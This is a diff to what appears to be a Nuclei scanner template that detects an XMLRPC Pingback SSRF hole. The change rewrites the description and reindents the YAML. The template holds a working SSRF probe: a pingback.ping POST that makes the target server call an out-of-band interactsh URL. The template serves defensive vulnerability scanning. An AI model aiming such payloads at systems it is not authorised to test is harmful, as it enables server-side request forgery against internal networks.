@@ -4,33 +4,33 @@ info:
   name: XMLRPC Pingback SSRF
   author: geeknik
   severity: high
-  description: XMLRPC Pingback leads to SSRF.
+  description: The system's XMLRPC Pingback feature is vulnerable. This could allow an attacker to force our server to access internal systems, potentially exposing sensitive data. The IT team should review and secure this functionality.
   reference:
-    - https://hackerone.com/reports/406387
+  - https://hackerone.com/reports/406387
   metadata:
     max-request: 1
   tags: xmlrpc,hackerone,ssrf,generic,vuln
 
 http:
-  - raw:
-      - |
-        POST /xmlrpc/pingback HTTP/1.1
-        Host: {{Hostname}}
-        Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+- raw:
+  - |
+    POST /xmlrpc/pingback HTTP/1.1
+    Host: {{Hostname}}
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
 
-        <?xml version="1.0" encoding="UTF-8"?>
-        <methodCall>
-        <methodName>pingback.ping</methodName>
-        <params>
-        <param>
-        <value>http://{{interactsh-url}}</value>
-        </param>
-        </params>
-        </methodCall>
+    <?xml version="1.0" encoding="UTF-8"?>
+    <methodCall>
+    <methodName>pingback.ping</methodName>
+    <params>
+    <param>
+    <value>http://{{interactsh-url}}</value>
+    </param>
+    </params>
+    </methodCall>
 
-    matchers:
-      - type: word
-        part: interactsh_protocol
-        words:
-          - "http"
+  matchers:
+  - type: word
+    part: interactsh_protocol
+    words:
+    - "http"
 # digest: 490a0046304402200d8a93c4079517be68668f1d73c1a2c187451b8e4b2b104f91b74afd5c2ace2f02203166baebbacd037f078febc1f069cc2d0308b732f94bd6cf90ca5a931c52e7db:922c64590222798bb761d5b6d8e72950
